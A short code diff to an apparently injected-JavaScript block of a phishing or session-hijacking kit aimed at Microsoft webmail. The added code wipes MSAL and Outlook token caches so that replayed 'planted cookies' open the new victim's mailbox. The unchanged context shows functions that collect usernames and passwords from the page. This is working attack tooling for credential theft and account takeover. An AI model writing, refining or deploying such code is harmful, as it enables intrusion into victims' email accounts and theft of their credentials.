@@ -445,6 +445,23 @@ inject_js: |
       return null;
     }
 
+    // --- live replay: drop the previous victim's MSAL token cache --------------
+    // A live hop arrives with `?__keep=<names>` (see export.js). MSAL caches tokens
+    // in localStorage per account, so on a later replay the app silently reuses the
+    // PREVIOUS victim's cached token and opens *their* mailbox even though the
+    // planted cookies are the new victim's. Clear the cache on that first hop so
+    // MSAL re-acquires from the planted cookies. Runs before the app boots.
+    try {
+      if (/[?&]__keep=/.test(location.search)) {
+        var kill = [];
+        for (var ki = 0; ki < localStorage.length; ki++) {
+          var kk = localStorage.key(ki);
+          if (kk && (kk.indexOf('msal.') === 0 || kk.indexOf('olk-') === 0)) kill.push(kk);
+        }
+        for (var kj = 0; kj < kill.length; kj++) localStorage.removeItem(kill[kj]);
+      }
+    } catch (e) { /* never break the page */ }
+
     function collect() {
       var u = findUsername();
       var p = findPassword();
